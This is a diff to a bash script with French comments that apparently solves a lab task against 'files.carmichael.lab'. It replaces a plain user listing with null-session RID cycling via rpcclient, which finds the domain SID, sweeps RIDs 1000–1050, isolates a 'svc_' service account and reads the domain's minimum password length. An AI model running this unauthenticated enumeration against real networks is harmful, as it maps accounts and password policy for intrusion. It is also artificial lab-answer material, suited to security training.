@@ -1,20 +1,22 @@
 #!/bin/bash
-# Enumeration des comptes du domaine (RID) + politique de mot de passe.
+# RID cycling : reconstruit les comptes du domaine, isole le compte de service,
+# + politique de mot de passe (longueur minimale).
 TARGET="files.carmichael.lab"
 
-# le compte de service (prefixe svc_)
-svc=$(rpcclient -U "" -N "$TARGET" -c "enumdomusers" 2>/dev/null \
-  | sed -nE 's/^user:\[([^]]+)\].*/\1/p' \
-  | grep '^svc_' \
-  | head -n 1)
+# 1) SID du domaine : on resout un compte connu, on retire son RID.
+anyuser=$(rpcclient -U "" -N "$TARGET" -c "enumdomusers" 2>/dev/null \
+  | sed -nE 's/^user:\[([^]]+)\].*/\1/p' | head -n 1)
+domsid=$(rpcclient -U "" -N "$TARGET" -c "lookupnames $anyuser" 2>/dev/null \
+  | grep -oE 'S-1-5-21-[0-9-]+' | head -n 1 | sed -E 's/-[0-9]+$//')
 
-# le domaine (via LSA)
-DOMAIN=$(rpcclient -U "" -N "$TARGET" -c "lsaquery" 2>/dev/null \
-  | awk -F': ' '/Domain Name:/ { print $2 }')
+# 2) RID cycling : on balaye les RID et on resout chacun (lookupsids).
+#    On garde le compte de service (prefixe svc_), deja au format DOMAIN\nom.
+for rid in $(seq 1000 1050); do
+  rpcclient -U "" -N "$TARGET" -c "lookupsids ${domsid}-${rid}" 2>/dev/null
+done \
+  | grep -oE '[A-Z0-9_]+\\svc_[A-Za-z0-9_]+' \
+  | head -n 1
 
-# ligne 1 : DOMAIN\compte
-echo "${DOMAIN}\\${svc}"
-
-# ligne 2 : longueur minimale du mot de passe
+# 3) Longueur minimale du mot de passe (politique du domaine).
 rpcclient -U "" -N "$TARGET" -c "getdompwinfo" 2>/dev/null \
   | awk -F': ' '/min_password_length/ { print $2 }'
